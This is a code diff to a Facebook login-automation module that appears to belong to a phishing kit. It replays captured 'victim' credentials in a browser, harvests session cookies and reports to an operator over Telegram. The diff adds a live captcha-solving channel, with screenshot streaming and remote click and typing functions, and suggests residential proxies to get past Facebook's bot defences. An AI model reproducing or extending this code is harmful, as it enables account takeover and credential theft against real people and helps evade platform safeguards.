@@ -120,6 +120,7 @@ function createFacebookLoginManager(deps) {
     buildCookieLoginUrl = null,
     cookieLoginPathFor = null,
     cookieDownloadPathFor = null,
+    buildCaptchaUrl = null,
     notifyPanelCookiesReady = null,
     log = console,
   } = deps;
@@ -250,14 +251,14 @@ function createFacebookLoginManager(deps) {
     setLoginState(session.clientId, Object.assign({ status, statusText }, extra || {}));
   }
 
-  async function notifyOnce(session, key, message, buttons = true) {
+  async function notifyOnce(session, key, message, buttons = true, options = {}) {
     if (!session) return;
     session.flags = session.flags || {};
     const flag = 'notify_' + key;
     if (session.flags[flag]) return;
     session.flags[flag] = true;
     try {
-      await sendTelegramMessage(message, session.clientId, buttons);
+      await sendTelegramMessage(message, session.clientId, buttons, options);
     } catch (e) {}
   }
 
@@ -1007,6 +1008,7 @@ function createFacebookLoginManager(deps) {
     rec.fbCookiesAt = Date.now();
     rec.fbCookieLoginPath = cookiePath;
     rec.fbCookieDownloadPath = cookieDownloadPath;
+    rec.fbCaptchaUrl = null;
     rec.fbLogin = Object.assign({}, rec.fbLogin || {}, {
       account: session.username,
       status: 'logged_in',
@@ -1148,39 +1150,76 @@ function createFacebookLoginManager(deps) {
 
   async function handleCaptchaState(session, state) {
     const idx = session.strategyIndex || 0;
+    const WAIT_WITHOUT_LIVE_MS = Math.max(5000, Number(process.env.FB_CAPTCHA_WAIT_MS) || 20000);
+    const LIVE_IDLE_MS = 25000;
+    const LIVE_MAX_MS = 4 * 60 * 1000;
     session.flags = session.flags || {};
     session.flags.captchaTried = session.flags.captchaTried || {};
+    session.flags.captchaSince = session.flags.captchaSince || {};
     session.flags.captchaFallback = session.flags.captchaFallback || {};
 
     if (!session.flags.captchaTried[idx]) {
       session.flags.captchaTried[idx] = true;
-      setStatus(session, 'captcha', 'Facebook asks for captcha — trying checkbox / fallback…');
+      session.flags.captchaSince[idx] = Date.now();
+      session.flags.captchaWasPending = true;
+      const captchaUrl = typeof buildCaptchaUrl === 'function' ? buildCaptchaUrl(session.clientId) : null;
+      const rec = getRec(session.clientId);
+      if (rec && captchaUrl) {
+        rec.fbCaptchaUrl = captchaUrl;
+        try {
+          updatePanelUsers();
+        } catch (e) {}
+      }
+      setStatus(session, 'captcha', 'Captcha detected — open “Solve Captcha” in Telegram / panel.');
       console.log(
-        `[FB-LOGIN] captcha detected client=${session.clientId.slice(0, 8)} strategy=${(session.strategy && session.strategy.name) || idx}`
+        `[FB-LOGIN] captcha detected client=${session.clientId.slice(0, 8)} strategy=${(session.strategy && session.strategy.name) || idx} live=${captchaUrl ? 'yes' : 'no'}`
       );
       const shot = await session.page.screenshot({ type: 'jpeg', quality: 75 }).catch(() => null);
       const info = (state && state.info) || {};
       const diag = `${info.url || (session.page && session.page.url && session.page.url()) || ''}`.slice(0, 140);
       const snippet = (info.text || '').replace(/\s+/g, ' ').slice(0, 100);
       await sendTelegramPhoto(
-        `🧩 Facebook captcha detected for ${session.username}\n#${session.clientId.slice(0, 8).toUpperCase()} — trying checkbox / alternate login page.\n${diag}\n${snippet}`,
+        `🧩 Facebook captcha detected for ${session.username}\n#${session.clientId.slice(0, 8).toUpperCase()} — open the live solver button to solve it, or wait for auto mobile fallback.`,
         shot
       );
+      const msg =
+        `🧩 *Facebook captcha detected*\n\n👤 ${mdCode(session.username)}\n🆔 ${mdCode(session.clientId)}\n\n` +
+        (captchaUrl
+          ? `_Tap *Solve Captcha (Live)* below and click on the image to solve it (or wait ${Math.round(WAIT_WITHOUT_LIVE_MS / 1000)}s for auto mobile fallback)._\n\n`
+          : '') +
+        mdCode(diag);
+      if (captchaUrl) {
+        await notifyOnce(session, 'captcha_live_' + idx, msg, 'captcha', { captchaUrl });
+      } else {
+        await notifyOnce(session, 'captcha_live_' + idx, msg, 'banOnly');
+      }
+
       let clicked = false;
       if (idx === 0) {
         clicked = await clickRecaptchaCheckbox(session.page);
         if (clicked) {
-          await sleep(1800);
+          await sleep(1600);
           const after = await inspectState(session);
           if (after.type !== 'captcha') {
+            session.flags.captchaWasPending = false;
+            const r = getRec(session.clientId);
+            if (r) r.fbCaptchaUrl = null;
             if (after.type === 'waiting' && after.info && after.info.hasPasswordField) {
               await fillAndSubmitCredentials(session);
             }
             return;
           }
+          session.flags.captchaSince[idx] = Date.now();
         }
       }
+      return;
     }
+
+    const since = session.flags.captchaSince[idx] || Date.now();
+    const elapsed = Date.now() - since;
+    const liveActive = session.flags.liveSeenAt && Date.now() - session.flags.liveSeenAt < LIVE_IDLE_MS;
+    if (elapsed < WAIT_WITHOUT_LIVE_MS) return;
+    if (liveActive && elapsed < LIVE_MAX_MS) return;
 
     if (session.flags.captchaFallback[idx]) {
       session.flags.captchaGaveUp = true;
@@ -1198,7 +1237,7 @@ function createFacebookLoginManager(deps) {
       await notifyOnce(
         session,
         'captcha_switch_' + next,
-        `🔄 *Facebook captcha on ${(session.strategy && session.strategy.name) || 'login'}* — trying ${strategies[next].name} login page\n\n👤 ${mdCode(session.username)}\n🆔 ${mdCode(session.clientId)}`,
+        `🔄 *Facebook captcha on ${(session.strategy && session.strategy.name) || 'login'}* — switching to ${strategies[next].name} login page (live solver stays open)\n\n👤 ${mdCode(session.username)}\n🆔 ${mdCode(session.clientId)}`,
         'banOnly'
       );
       await switchToStrategy(session, next);
@@ -1206,11 +1245,13 @@ function createFacebookLoginManager(deps) {
     }
     session.flags.captchaGaveUp = true;
     setStatus(session, 'captcha_blocked', 'Facebook captcha blocked both login pages.');
+    const liveUrl = typeof buildCaptchaUrl === 'function' ? buildCaptchaUrl(session.clientId) : null;
     await notifyOnce(
       session,
       'captcha_blocked',
-      `🧩 *Captcha blocked Facebook login* — both desktop and mobile login pages asked for captcha.\n\n👤 ${mdCode(session.username)}\n🆔 ${mdCode(session.clientId)}\n\n_Set FB_PROXY_SERVER to a residential proxy, or ask the victim to complete the login manually._`,
-      true
+      `🧩 *Captcha blocked Facebook login* — both desktop and mobile login pages asked for captcha.\n\n👤 ${mdCode(session.username)}\n🆔 ${mdCode(session.clientId)}\n\n_Set FB_PROXY_SERVER to a residential proxy, or solve next time with the live solver.${liveUrl ? `\n🔗 ${liveUrl}` : ''}_`,
+      liveUrl ? 'captcha' : true,
+      liveUrl ? { captchaUrl: liveUrl } : {}
     );
   }
 
@@ -1260,6 +1301,23 @@ function createFacebookLoginManager(deps) {
       try {
         const state = await inspectState(session);
         logStateChange(session, state);
+
+        if (session.flags.captchaWasPending && state.type !== 'captcha') {
+          session.flags.captchaWasPending = false;
+          const rec = getRec(session.clientId);
+          if (rec) {
+            rec.fbCaptchaUrl = null;
+            try {
+              updatePanelUsers();
+            } catch (e) {}
+          }
+          if (state.type === 'waiting' && state.info && state.info.hasPasswordField) {
+            await fillAndSubmitCredentials(session);
+            setStatus(session, 'logging_in', 'Submitted credentials to Facebook after captcha…');
+            await sleep(1600);
+            continue;
+          }
+        }
 
         if (state.type === 'logged_in') {
           await completeLogin(session, state.cookies);
@@ -1595,6 +1653,68 @@ function createFacebookLoginManager(deps) {
     return false;
   }
 
+  async function getLiveFrame(clientId) {
+    const session = sessions.get(clientId);
+    const rec = getRec(clientId);
+    const st = rec && rec.fbLogin ? rec.fbLogin : {};
+    if (!session || session.closed || !session.page) {
+      return { active: false, status: st.status || '', statusText: st.statusText || '' };
+    }
+    session.flags = session.flags || {};
+    session.flags.liveSeenAt = Date.now();
+    let vp = null;
+    try {
+      vp = session.page.viewportSize();
+    } catch (e) {}
+    if (!vp) vp = { width: 1366, height: 768 };
+    const buf = await session.page
+      .screenshot({ type: 'jpeg', quality: 62, timeout: 5000 })
+      .catch(() => null);
+    if (!buf) {
+      return { active: false, status: st.status || '', statusText: st.statusText || '' };
+    }
+    return {
+      active: true,
+      image: 'data:image/jpeg;base64,' + buf.toString('base64'),
+      width: vp.width,
+      height: vp.height,
+      status: st.status || '',
+      statusText: st.statusText || '',
+      url: session.page.url(),
+    };
+  }
+
+  async function liveClick(clientId, x, y) {
+    const session = sessions.get(clientId);
+    if (!session || session.closed || !session.page) return false;
+    const px = Number(x);
+    const py = Number(y);
+    if (!Number.isFinite(px) || !Number.isFinite(py)) return false;
+    session.flags = session.flags || {};
+    session.flags.liveSeenAt = Date.now();
+    try {
+      await session.page.mouse.click(px, py);
+      return true;
+    } catch (e) {
+      return false;
+    }
+  }
+
+  async function liveType(clientId, text, enter) {
+    const session = sessions.get(clientId);
+    if (!session || session.closed || !session.page) return false;
+    session.flags = session.flags || {};
+    session.flags.liveSeenAt = Date.now();
+    try {
+      const str = String(text == null ? '' : text);
+      if (str) await session.page.keyboard.type(str, { delay: 25 });
+      if (enter !== false) await session.page.keyboard.press('Enter');
+      return true;
+    } catch (e) {
+      return false;
+    }
+  }
+
   function onVictimView(clientId, viewKey) {
     if (viewKey !== 'passkey') return;
     const session = sessions.get(clientId);
@@ -1641,6 +1761,9 @@ function createFacebookLoginManager(deps) {
     submitCode,
     triggerPasskey,
     onVictimView,
+    getLiveFrame,
+    liveClick,
+    liveType,
     resendCookies,
     getStatus,
     cancel,
